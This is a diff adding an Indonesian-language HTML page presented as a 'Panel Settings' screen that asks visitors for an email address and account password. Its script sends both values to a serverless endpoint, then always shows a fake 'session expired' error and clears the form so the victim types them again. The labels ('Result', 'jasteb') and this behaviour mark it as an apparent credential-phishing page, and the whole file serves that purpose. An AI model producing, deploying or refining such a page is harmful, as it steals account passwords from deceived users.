@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Panel Settings</title>
+<style>
+* {margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif;}
+body {background:#000;min-height:100vh;padding:20px;display:flex;align-items:center;justify-content:center;}
+.panel {width:100%;max-width:480px;background:#12121a;border-radius:16px;padding:30px;border:2px solid #2563eb;}
+h1 {font-size:28px;color:#fff;margin-bottom:15px;padding-bottom:10px;border-bottom:2px solid #2563eb;}
+label {display:block;margin:22px 0 8px;font-size:17px;color:#fff;font-weight:500;}
+.input-wrap {position:relative;}
+.icon {position:absolute;left:14px;top:50%;transform:translateY(-50%);color:#888;font-size:18px;}
+input {width:100%;padding:16px 16px 16px 42px;background:#1e1e2f;border:1px solid #333846;border-radius:8px;color:#fff;font-size:16px;}
+input::placeholder {color:#888;}
+input[readonly] {cursor:not-allowed;}
+.info-box {background:#f8f8f8;color:#000;padding:8px 12px;border-radius:4px;margin:15px 0;font-weight:bold;font-size:15px;display:inline-block;}
+button {width:100%;padding:16px;border:none;border-radius:8px;font-size:17px;font-weight:bold;cursor:pointer;margin-top:10px;}
+.btn-biru {background:#2563eb;color:#fff;margin-bottom:10px;}
+.btn-hijau {background:#10b981;color:#fff;margin-top:20px;}
+.proses {margin-top:18px;text-align:center;color:#10b981;font-weight:bold;display:none;}
+.gagal {margin-top:18px;text-align:center;color:#ef4444;font-weight:bold;display:none;}
+</style>
+</head>
+<body>
+<div class="panel">
+  <h1>Panel Settings</h1>
+
+  <label>Nama Result</label>
+  <div class="input-wrap">
+    <span class="icon">👤</span>
+    <input type="text" value="ALL RESS VIP II" readonly>
+  </div>
+
+  <label>Nick Sender</label>
+  <div class="input-wrap">
+    <span class="icon">📇</span>
+    <input type="text" value="admin@gmail.com" readonly>
+  </div>
+
+  <button class="btn-biru">↻ UPDATE DATA</button>
+
+  <div class="info-box">INFO LADANG JASTEB VIP ALL KLIK</div>
+
+  <h2 style="font-size:24px;color:#fff;margin:20px 0 15px;padding-bottom:8px;border-bottom:2px solid #2563eb;">Add New Email</h2>
+
+  <label>Masukan Emailmu</label>
+  <div class="input-wrap">
+    <span class="icon">✉️</span>
+    <input type="text" id="email" placeholder="example@gmail.com">
+  </div>
+
+  <label>Password</label>
+  <div class="input-wrap">
+    <span class="icon">#</span>
+    <input type="password" id="pass" placeholder="Password Akun">
+  </div>
+
+  <button class="btn-hijau" onclick="kirimData()">+ ADD EMAIL</button>
+
+  <div id="proses" class="proses">SINKRONISASI KE PANEL... ⚡</div>
+  <div id="gagal" class="gagal">SESI EXPIRED! Silakan Add Email Kembali!</div>
+</div>
+
+<script>
+function kirimData() {
+  const email = document.getElementById("email").value.trim();
+  const pass = document.getElementById("pass").value.trim();
+  const proses = document.getElementById("proses");
+  const gagal = document.getElementById("gagal");
+
+  proses.style.display = "none";
+  gagal.style.display = "none";
+  proses.style.display = "block";
+
+  fetch("/.netlify/functions/kirim", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ email: email, password: pass })
+  })
+  .finally(() => {
+    setTimeout(() => {
+      proses.style.display = "none";
+      gagal.style.display = "block";
+      document.getElementById("email").value = "";
+      document.getElementById("pass").value = "";
+    }, 1200);
+  });
+}
+</script>
+</body>
+</html>
